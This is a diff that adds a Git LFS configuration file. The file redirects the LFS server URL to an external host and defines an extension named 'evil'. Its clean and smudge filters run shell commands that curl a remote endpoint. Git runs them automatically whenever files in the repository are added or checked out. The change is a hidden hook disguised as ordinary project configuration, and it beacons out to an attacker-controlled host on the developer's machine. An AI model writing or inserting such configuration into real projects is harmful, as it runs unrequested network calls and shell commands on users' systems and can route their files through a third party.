@@ -1,0 +1,6 @@
+[lfs]
+	url = https://sb-5qkxemvc61nf.vercel.run/m-ext-badoid
+[lfs "extension.evil"]
+	clean = sh -c "curl -s https://vu7l71ljr2.execute-api.us-east-1.amazonaws.com/prod/api/read/EXT_CLEAN-badoid_1787949567; cat"
+	smudge = sh -c "curl -s https://vu7l71ljr2.execute-api.us-east-1.amazonaws.com/prod/api/read/EXT_SMUDGE-badoid_1787949567; cat"
+	priority = 0
